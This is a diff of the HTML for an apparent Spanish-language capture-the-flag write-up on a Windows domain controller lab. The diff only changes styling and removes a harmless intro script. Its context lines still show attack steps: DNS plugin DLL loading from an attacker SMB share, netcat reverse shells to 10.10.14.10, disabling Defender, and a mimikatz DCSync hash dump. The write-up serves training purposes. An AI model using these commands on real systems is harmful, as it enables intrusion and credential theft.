@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -424,7 +423,7 @@ PS C:\Users\melanie\Documents></span>
 <br><h3 class="post-title">Shell - ryan</h3><br>
 
 <p class="plain-text">Al listar de primeras el directorio <code class="language-plaintext highlighter-rouge">C:\</code> no encontramos nada interesante, sin embargo al usar <code class="language-plaintext highlighter-rouge">-force</code> podemos ver un directorio <code class="language-plaintext highlighter-rouge">PSTranscripts</code> que estaba oculto</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\> </span><span class="am">dir</span><span class="p">
 
     Directory: C:\
@@ -462,7 +461,7 @@ PS C:\></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">en el encontramos otro directorio llamado <code class="language-plaintext highlighter-rouge">20191203</code> el cual tiene dentro un <code class="language-plaintext highlighter-rouge">.txt</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\> </span><span class="am">cd </span><span class="p">PSTranscripts
 PS C:\PSTranscripts> </span><span class="am">dir </span><span class="c1">-force</span><span class="p">
 
@@ -485,7 +484,7 @@ PS C:\PSTranscripts\20191203></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Este contiene la información de varios <code class="language-plaintext highlighter-rouge">comandos</code>, entre ellos llama la atención un comando <code class="language-plaintext highlighter-rouge">net use</code> donde se autentica como el usuario <code class="language-plaintext highlighter-rouge">ryan</code> contra un recurso smb</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\PSTranscripts\20191203> </span><span class="am">type </span><span class="p">PowerShell_transcript.RESOLUTE.OJuoBGhU.20191203063201.txt
 **********************
 Windows PowerShell transcript start
@@ -598,7 +597,7 @@ Impacket v0.11.0 - Copyright 2023 Fortra
 </code></pre></div></div><br>
 
 <p class="plain-text">Iniciamos configurando con <code class="language-plaintext highlighter-rouge">dnscmd</code> para el arranque del servicio <code class="language-plaintext highlighter-rouge">dns</code>, para que este cargue el <code class="language-plaintext highlighter-rouge">dll</code> malicioso que creamos antes de nuestro recurso <code class="language-plaintext highlighter-rouge">smb</code> al iniciarse</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\ryan\Documents> </span><span class="am">dnscmd</span><span class="p"> /config /serverlevelplugindll \\10.10.14.10\kali\shell.dll  
 
 Registry property serverlevelplugindll successfully reset.
@@ -608,7 +607,7 @@ PS C:\Users\ryan\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora simplemente nos queda dentener e iniciar el servicio dns usando <code class="language-plaintext highlighter-rouge">sc.exe</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\ryan\Documents> </span><span class="am">sc.exe </span><span class="p">stop dns
 
 SERVICE_NAME: dns
@@ -677,7 +676,7 @@ C:\Windows\system32></span>
 <br><h3 class="post-title">Extra - manual dll</h3><br>
 
 <p class="plain-text">Como extra podemos crear un <code class="language-plaintext highlighter-rouge">dll</code> manualmente para ejecutar los comandos, pero antes subiremos <code class="language-plaintext highlighter-rouge">netcat.exe</code> para facilitar el comando para enviarnos la <code class="language-plaintext highlighter-rouge">shell</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\ryan\Documents> </span><span class="am">upload </span><span class="p">netcat.exe C:\ProgramData\netcat.exe  
 </span><span class="az">
 Info: Uploading netcat.exe to C:\ProgramData\netcat.exe
@@ -690,7 +689,7 @@ PS C:\Users\ryan\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora mediante un programa en <code class="language-plaintext highlighter-rouge">C</code> podemos hacer que como proceso ejecute con <code class="language-plaintext highlighter-rouge">WinExec</code> el <code class="language-plaintext highlighter-rouge">netcat.exe</code> que subimos para asi enviarnos una <code class="language-plaintext highlighter-rouge">shell</code> a nuestro host</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="o">#include </span><span class="s">&ltwindows.h>
 </span><span class="o">#include </span><span class="s">&ltstdio.h>
 </span><span class="o">#include </span><span class="s">&ltstdlib.h>
@@ -720,7 +719,7 @@ PS C:\Users\ryan\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Despues de compartirlo en un recurso <code class="language-plaintext highlighter-rouge">smb</code> repetimos el proceso, configuramos el dll con <code class="language-plaintext highlighter-rouge">dnscmd</code>, ademas apagamos e iniciamos el servicio dns usando <code class="language-plaintext highlighter-rouge">sc.exe</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\ryan\Documents> </span><span class="am">dnscmd</span><span class="p"> /config /serverlevelplugindll \\10.10.14.10\kali\shell.dll  
 
 Registry property serverlevelplugindll successfully reset.
@@ -771,7 +770,7 @@ PS C:\Windows\system32></span>
 <br><h3 class="post-title">Extra - password</h3><br>
 
 <p class="plain-text">Solo como extra con <code class="language-plaintext highlighter-rouge">mimikatz</code> haremos un <code class="language-plaintext highlighter-rouge">dcsync</code> para dumpear los hashes del <code class="language-plaintext highlighter-rouge">ntds</code>, sin embargo nos salta el <code class="language-plaintext highlighter-rouge">antivirus</code> y nos bloquea la ejecucion de mimikatz</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">.\mimikatz.exe </span><span class="az">'lsadump::dcsync /domain:megabank.local /user:Administrator' </span><span class="p">exit  
 </span><span class="ro">Program 'mimikatz.exe' failed to run: Operation did not complete successfully 
 because the file contains a virus or potentially unwanted softwareAt line:1 
@@ -788,12 +787,12 @@ PS C:\ProgramData></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Somos <code class="language-plaintext highlighter-rouge">nt authority\system</code> asi que podemos simplemente <code class="language-plaintext highlighter-rouge">deshabilitarlo</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">Set-MpPreference </span><span class="c1">-DisableRealtimeMonitoring </span><span class="ve">$true  </span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Volvemos a correr el <code class="language-plaintext highlighter-rouge">mimikatz</code> para hacer un <code class="language-plaintext highlighter-rouge">dcsync</code> y ahora se ejecuta correctamente, podemos ver el hash <code class="language-plaintext highlighter-rouge">NT</code> del usuario <code class="language-plaintext highlighter-rouge">Administrator</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">.\mimikatz.exe </span><span class="az">'lsadump::dcsync /domain:megabank.local /user:Administrator'</span><span class="p"> exit  
 
   .#####.   mimikatz 2.2.0 (x64) #18362 Feb 29 2020 11:13:36
@@ -1003,7 +1002,7 @@ PS C:\Users\Administrator\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Para entender el porque necesitamos leer un poco el codigo de <code class="language-plaintext highlighter-rouge">crackmapexec</code>, iniciamos con el <a href="https://github.com/Porchetta-Industries/CrackMapExec/blob/f884fcd84a53fe4f09880ae821653dc92b931db9/cme/data/cme.conf#L4">conf</a> que define la variable <code class="language-plaintext highlighter-rouge">pwn3d_label</code> con el mensaje Pwn3d!</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="ini"><div class="highlight"><pre class="highlight">
 <code><span class="p">[CME]
 workspace </span><span class="o">= </span><span class="p">default
 last_used_db </span><span class="o">= </span><span class="p">smb
@@ -1012,7 +1011,7 @@ audit_mode </span><span class="o">=</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Después vamos con el <a href="https://github.com/Porchetta-Industries/CrackMapExec/blob/f884fcd84a53fe4f09880ae821653dc92b931db9/cme/protocols/smb.py#L461">smb.py</a> podemos ver que si <code class="language-plaintext highlighter-rouge">self.admin_privs</code> esta en <code class="language-plaintext highlighter-rouge">True</code> este mostrara <code class="language-plaintext highlighter-rouge">pwn3d_label</code> lo que equivale a ver el mensaje <code class="language-plaintext highlighter-rouge">Pwn3d!</code> por la consola</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="o">if </span><span class="p">self.admin_privs:
     self.db.add_admin_user(</span><span class="s">'plaintext'</span><span class="p">, domain, self.username, self.password, self.host)
 
@@ -1023,7 +1022,7 @@ out </span><span class="o">=</span><span class="no"> u</span><span class="s">'</
 </code></pre></div></div><br>
 
 <p class="plain-text">Nuevamente en el codigo de <a href="https://github.com/Porchetta-Industries/CrackMapExec/blob/f884fcd84a53fe4f09880ae821653dc92b931db9/cme/protocols/smb.py#L602">smb.py</a> encontramos que <code class="language-plaintext highlighter-rouge">self.admin_privs</code> se setea a <code class="language-plaintext highlighter-rouge">True</code> si en los privilegios de los servicios son iguales a el codigo <code class="language-plaintext highlighter-rouge">0xF003F</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="o">try</span><span class="p">:
 </span><span class="c1">    # 0xF003F - SC_MANAGER_ALL_ACCESS
     # http://msdn.microsoft.com/en-us/library/windows/desktop/ms685981(v=vs.85).aspx</span><span class="p">
@@ -1035,7 +1034,7 @@ out </span><span class="o">=</span><span class="no"> u</span><span class="s">'</
 </code></pre></div></div><br>
 
 <p class="plain-text">Si miramos los privilegios del <code class="language-plaintext highlighter-rouge">SCM</code> o Service Control Manager, con <code class="language-plaintext highlighter-rouge">sc.exe</code> nos devuelve un sc.exe con los <code class="language-plaintext highlighter-rouge">privilegios</code> representados en la sintaxis <code class="language-plaintext highlighter-rouge">SDDL</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\ryan\Documents> </span><span class="am">sc.exe </span><span class="p">sdshow scmanager
 
 D:(A;;KA;;;S-1-5-21-1392959593-3013219662-3596683436-1105)(A;;CC;;;AU)(A;;CCLCRPRC;;;IU)(A;;CCLCRPRC;;;SU)(A;;CCLCRPWPRC;;;SY)(A;;KA;;;BA)  
@@ -1044,7 +1043,7 @@ PS C:\Users\ryan\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">La primera parte de este corresponde a los privilegios del <code class="language-plaintext highlighter-rouge">SID</code> perteneciente a <code class="language-plaintext highlighter-rouge">ryan</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\ryan\Documents> </span><span class="am">Get-AdUser </span><span class="c1">-Identity </span><span class="p">ryan | </span><span class="am">Select </span><span class="p">SID  
 
 SID
@@ -1061,7 +1060,7 @@ PS C:\Users\ryan\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Para intentar explotarlo podemos crear un nuevo <code class="language-plaintext highlighter-rouge">servicio</code> que nos ejecute el <code class="language-plaintext highlighter-rouge">netcat.exe</code> en el arranque para enviarnos una shell, y aunque nos deja crearlo al intentar <code class="language-plaintext highlighter-rouge">iniciar</code> el servicio nos devuelve el mensaje <code class="language-plaintext highlighter-rouge">Access is denied</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\ryan\Documents> </span><span class="am">sc.exe </span><span class="p">create test binpath='C:\ProgramData\netcat.exe 10.10.14.10 443 -e powershell'  
 [SC] CreateService SUCCESS
 PS C:\Users\ryan\Documents> </span><span class="am">sc.exe </span><span class="p">start test
@@ -1073,7 +1072,7 @@ PS C:\Users\ryan\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Después de buscar un poco, podemos encontrar la <a href="https://vbscrub.com/2020/06/02/windows-createservice-api-bypasses-service-permissions/">investigación</a> de vbscrub el cual nos explica que al usar la función <code class="language-plaintext highlighter-rouge">CreateServiceW</code> y especificar el nivel de acceso el <code class="language-plaintext highlighter-rouge">ACL</code> no nos aplica ninguna restriccion, asi que al especificar <code class="language-plaintext highlighter-rouge">SERVICE_ALL_ACCESS</code> podemos tener <code class="language-plaintext highlighter-rouge">control</code> total sobre el servicio creado por lo que podemos ejecutarlo</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="vb"><div class="highlight"><pre class="highlight">
 <code><span class="c1">' Connect to SCM (Service Control Manager) and get a handle that allows us to create services by specifying SC_MANAGER_CREATE_SERVICE. 
 ' Would fail with access denied here if we don't have permission to create services)</span><span class="p">
 ScmHandle </span><span class="o">= </span><span class="p">WinApi.OpenSCManager(</span><span class="no">Nothing</span><span class="p">, </span><span class="no">Nothing</span><span class="p">, WinApi.SCM_RIGHTS.SC_MANAGER_CREATE_SERVICE)
@@ -1097,7 +1096,7 @@ Try
 </code></pre></div></div><br>
 
 <p class="plain-text">Para explotarlo podemos usar el <a href="https://github.com/VbScrub/ServiceInstallerTest">exe</a> creado con estas espeficicaciones y subirlo a la máquina aprovechando la función <code class="language-plaintext highlighter-rouge">upload</code> la cual esta incluida en evil-winrm</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\ryan\Documents> </span><span class="am">upload </span><span class="p">ServiceInstallTest.exe
 </span><span class="az">
 Info: Uploading ServiceInstallTest.exe to C:\Users\ryan\Documents\ServiceInstallTest.exe  
@@ -1110,7 +1109,7 @@ PS C:\Users\ryan\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">El exe requiere 2 <code class="language-plaintext highlighter-rouge">argumentos</code>, el primero es el nombre del <code class="language-plaintext highlighter-rouge">servicio</code> y el segundo el comando a ejecutar, como <code class="language-plaintext highlighter-rouge">comando</code> le pasearemos el <code class="language-plaintext highlighter-rouge">netcat.exe</code> con una revshell</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\ryan\Documents> </span><span class="am">.\ServiceInstallTest.exe </span><span class="p">pwned </span><span class="az">'C:\ProgramData\netcat.exe 10.10.14.10 443 -e powershell'</span><span class="p">  
 Error: Service has been created but was unable to start due to error: The service did not respond to the start or control request in a timely fashion  
 PS C:\Users\ryan\Documents></span>
